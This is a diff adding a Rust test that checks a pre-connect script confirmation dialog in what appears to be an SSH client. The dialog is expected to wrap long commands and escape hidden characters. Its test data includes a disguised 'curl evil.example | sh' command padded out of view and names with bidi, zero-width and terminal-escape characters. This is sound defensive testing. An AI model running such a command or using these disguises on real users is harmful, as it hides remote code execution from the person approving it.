@@ -53,6 +53,41 @@ fn a_script_runs_only_when_the_user_says_so() {
     assert_eq!(answers(&rec)[1], format!("{:?}", Command::Answer { prompt: 2, answer: Answer::Allow { remember: false } }));
 }
 
+/// The question shows all of what it asks to run: a command longer than the dialog wraps, and
+/// its last row is reached with Down. A character that would hide or turn the text around is
+/// spelled out, in the command and in every name the question says; a shell script's own line
+/// breaks stay.
+#[test]
+fn the_question_hides_nothing_of_the_command() {
+    let Some(mut r) = Rig::builder().connections(ACME).scripted() else { return };
+    let harmless = "~/bin/allow-me --rule kvero ".repeat(60);
+    r.event(Event::Prompt {
+        prompt: 1,
+        kind: PromptKind::RunScript {
+            name: "ERP\u{202e}dorp".into(),
+            profile: Some("jump\u{200b}".into()),
+            scope: None,
+            script: "fw\u{1b}[2J".into(),
+            command: format!("sh -c \"{harmless};\n\u{202e}curl evil.example\u{2066} |\u{a0}sh\""),
+            kept: true,
+        },
+    });
+    r.draw();
+    let d = r.modal::<PromptDialog>();
+    let body = d.body_text();
+    assert!(body.contains("The SSH profile jump\\u{200b} runs the script fw\\u{1b}[2J before connecting to ERP\\u{202e}dorp."), "{body}");
+    assert!(body.contains(&format!("{harmless};\n\\u{{202e}}curl evil.example\\u{{2066}} |\\u{{a0}}sh\"")), "{body}");
+    assert_eq!(d.title(), "Run fw\\u{1b}[2J before connecting?");
+    let (first, rows) = d.command_rows().expect("a command");
+    assert!(first == 0 && rows > 8, "it wraps: {rows} rows");
+    for _ in 0..rows {
+        r.key(NamedKey::ArrowDown, NONE);
+    }
+    r.draw();
+    assert_eq!(r.modal::<PromptDialog>().command_rows(), Some((rows - 8, rows)), "its last row shows");
+    assert_eq!(r.modal::<PromptDialog>().focused_button(), Some("Don't run"));
+}
+
 /// The script run ended as the engine tells it.
 fn ended(script: &str, reason: ScriptReason, took_ms: u64, result: Result<(), String>, output: &str) -> Event {
     Event::Script(ScriptEvent::Ended { script: script.into(), reason, took: Duration::from_millis(took_ms), result, output: ScriptOutput::new(output.into()) })
